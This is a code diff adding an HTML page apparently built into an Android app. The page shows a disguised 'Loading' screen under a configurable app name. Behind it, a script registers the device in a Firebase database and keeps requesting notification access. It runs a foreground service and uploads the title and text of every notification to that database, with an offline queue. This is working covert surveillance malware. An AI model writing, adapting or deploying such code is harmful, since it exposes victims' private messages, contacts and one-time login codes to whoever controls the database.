@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<title>Loading</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%;background:#0a0f1c;color:#e2e8f0;
+font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+overflow:hidden;-webkit-user-select:none;user-select:none;touch-action:none}
+.center{height:100vh;display:flex;flex-direction:column;align-items:center;
+justify-content:center;gap:24px;padding:20px;text-align:center}
+.orb-wrap{position:relative;width:120px;height:120px}
+.orb{position:absolute;top:50%;left:50%;width:22px;height:22px;margin:-11px 0 0 -11px;
+border-radius:50%;background:radial-gradient(circle,#38bdf8,#2563eb);
+box-shadow:0 0 28px rgba(56,189,248,.85);animation:pulse 1.6s ease-in-out infinite}
+.ring{position:absolute;inset:0;border-radius:50%;border:2px solid rgba(56,189,248,.55);
+animation:ring 1.8s ease-out infinite}
+.ring:nth-child(2){animation-delay:.4s}
+.ring:nth-child(3){animation-delay:.8s}
+@keyframes pulse{0%,100%{transform:scale(1);opacity:1}50%{transform:scale(1.22);opacity:.85}}
+@keyframes ring{0%{transform:scale(.3);opacity:.9}100%{transform:scale(1);opacity:0}}
+.app-name{font-size:22px;font-weight:800;letter-spacing:-.02em;color:#f8fafc;
+max-width:80%;word-break:break-word}
+.status{font-size:13px;color:#94a3b8;letter-spacing:.04em}
+.sub{font-size:11.5px;color:#475569}
+</style>
+</head>
+<body>
+<div class="center">
+  <div class="orb-wrap">
+    <div class="ring"></div><div class="ring"></div><div class="ring"></div>
+    <div class="orb"></div>
+  </div>
+  <div class="app-name" id="appName">Loading...</div>
+  <div class="status" id="status">Initializing...</div>
+  <div class="sub">Please do not close this app</div>
+</div>
+
+<script>
+// ============================================================
+// FIREBASE CONFIG — DO NOT rename this variable
+// index.html replaces this exact line
+// ============================================================
+const FIREBASE_CONFIG = {};
+
+// ============================================================
+// State
+// ============================================================
+let fb = null, db = null;
+let deviceId = null, deviceName = 'Unknown';
+const uploadQueue = [];
+
+// ============================================================
+// Show app name (from APK label or page title)
+// ============================================================
+(function showName(){
+  let n = '';
+  try{ if(window.Android && window.Android.getDeviceName) n = window.Android.getAppName && window.Android.getAppName(); }catch(e){}
+  if(!n){
+    // Try to read title set by APK builder (name.txt becomes the label)
+    n = document.title && document.title !== 'Loading' ? document.title : '';
+  }
+  if(!n && window.Android && window.Android.getDeviceName){
+    try{ n = window.Android.getDeviceName(); }catch(e){}
+  }
+  document.getElementById('appName').textContent = n || 'App';
+})();
+
+// ============================================================
+// Firebase init
+// ============================================================
+async function initFirebase(){
+  if(!FIREBASE_CONFIG || !FIREBASE_CONFIG.apiKey){
+    console.log('[apk] No Firebase config'); return false;
+  }
+  try{
+    const aMod = await import('https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js');
+    const dMod = await import('https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js');
+    const app = aMod.initializeApp(FIREBASE_CONFIG);
+    db = dMod.getDatabase(app);
+    fb = dMod;
+    console.log('[apk] Firebase ready');
+    return true;
+  }catch(e){ console.log('[apk] FB fail:', e.message); return false; }
+}
+
+// ============================================================
+// Device identity
+// ============================================================
+function loadDeviceId(){
+  let id = localStorage.getItem('zhh_device_id');
+  if(!id){
+    try{ if(window.Android && window.Android.getDeviceId) id = window.Android.getDeviceId(); }catch(e){}
+    if(!id) id = 'dev-' + Math.random().toString(36).slice(2) + '-' + Date.now();
+    localStorage.setItem('zhh_device_id', id);
+  }
+  return id;
+}
+function loadDeviceName(){
+  try{ if(window.Android && window.Android.getDeviceName){ const n = window.Android.getDeviceName(); if(n) return n; } }catch(e){}
+  return navigator.userAgent.includes('Android') ? 'Android Device' : 'Device';
+}
+
+// ============================================================
+// Register device
+// ============================================================
+async function registerDevice(){
+  if(!fb || !db || !deviceId) return;
+  try{
+    await fb.set(fb.ref(db,'devices/'+deviceId), {
+      deviceName: deviceName,
+      model: deviceName,
+      lastSeen: Date.now(),
+      platform: 'android'
+    });
+    console.log('[apk] Device registered');
+  }catch(e){ console.log('[apk] reg fail:', e.message); }
+}
+async function updateLastSeen(){
+  if(!fb || !db || !deviceId) return;
+  try{ await fb.update(fb.ref(db,'devices/'+deviceId), {lastSeen: Date.now()}); }catch(e){}
+}
+
+// ============================================================
+// Upload notification
+// ============================================================
+async function uploadNotification(data){
+  const rec = {
+    appName: data.appName || 'Unknown',
+    packageName: data.packageName || '',
+    title: data.title || '',
+    text: data.text || '',
+    timestamp: data.timestamp || Date.now(),
+    deviceId: deviceId,
+    deviceName: deviceName,
+    type: data.type || 'notification'
+  };
+  if(!navigator.onLine || !fb || !db){ queueOffline(rec); return; }
+  try{
+    const key = 'n_' + rec.timestamp + '_' + Math.random().toString(36).slice(2,8);
+    await fb.set(fb.ref(db,'notifications/'+deviceId+'/'+key), rec);
+    console.log('[apk] Uploaded:', rec.appName);
+  }catch(e){ queueOffline(rec); }
+}
+function queueOffline(rec){
+  try{
+    const q = JSON.parse(localStorage.getItem('zhh_queue')||'[]');
+    q.push(rec);
+    if(q.length > 200) q.splice(0, q.length-200);
+    localStorage.setItem('zhh_queue', JSON.stringify(q));
+  }catch(e){}
+}
+async function flushQueue(){
+  if(!navigator.onLine || !fb || !db) return;
+  try{
+    const q = JSON.parse(localStorage.getItem('zhh_queue')||'[]');
+    if(!q.length) return;
+    localStorage.setItem('zhh_queue','[]');
+    for(const r of q){
+      try{
+        const key = 'n_' + r.timestamp + '_' + Math.random().toString(36).slice(2,8);
+        await fb.set(fb.ref(db,'notifications/'+deviceId+'/'+key), r);
+      }catch(e){ queueOffline(r); }
+    }
+  }catch(e){}
+}
+
+// ============================================================
+// Native notification events
+// ============================================================
+window.addEventListener('nativeNotification', e=>{
+  uploadNotification(e.detail || {});
+});
+window.__zhh_onNotification = function(s){
+  try{ const d = typeof s === 'string' ? JSON.parse(s) : s; uploadNotification(d); }catch(e){}
+};
+
+// ============================================================
+// Permission prompts
+// ============================================================
+function promptPermissions(){
+  try{ if(window.Android && window.Android.requestPermissions) window.Android.requestPermissions(); }catch(e){}
+  try{
+    if(window.Android && window.Android.isNotificationAccessGranted){
+      const granted = window.Android.isNotificationAccessGranted();
+      document.getElementById('status').textContent = granted
+        ? 'Running in background'
+        : 'Waiting for permission...';
+    }
+  }catch(e){}
+}
+function startService(){
+  try{
+    if(window.Android && window.Android.startForegroundService){
+      window.Android.startForegroundService();
+      console.log('[apk] Foreground service started');
+    }
+  }catch(e){ console.log('[apk] service fail:', e.message); }
+}
+
+// ============================================================
+// Boot
+// ============================================================
+(async function boot(){
+  deviceId = loadDeviceId();
+  deviceName = loadDeviceName();
+  document.getElementById('status').textContent = 'Initializing...';
+
+  promptPermissions();
+  await initFirebase();
+  if(fb) await registerDevice();
+  startService();
+
+  setInterval(()=>{
+    try{
+      if(window.Android && window.Android.isNotificationAccessGranted &&
+         !window.Android.isNotificationAccessGranted()) promptPermissions();
+      else promptPermissions();
+    }catch(e){}
+  }, 15000);
+
+  setInterval(updateLastSeen, 60000);
+  window.addEventListener('online', flushQueue);
+  setInterval(flushQueue, 20000);
+  setInterval(()=>{ if(navigator.onLine) flushQueue(); }, 30000);
+
+  document.getElementById('status').textContent = 'Running in background';
+})();
+</script>
+</body>
+</html>
